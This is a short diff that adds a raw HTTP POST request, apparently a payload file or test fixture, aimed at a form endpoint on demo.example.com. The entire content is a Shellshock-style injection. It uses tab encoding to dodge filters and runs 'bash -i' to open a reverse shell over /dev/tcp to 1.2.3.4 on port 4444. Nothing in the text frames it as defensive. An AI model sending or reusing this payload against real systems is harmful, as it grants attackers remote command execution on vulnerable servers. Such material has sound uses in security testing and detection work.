@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 66
+Connection: close
+
+data=()%09{%09:;};%09bash%09-i%09>&%09/dev/tcp/1.2.3.4/4444%090>&1
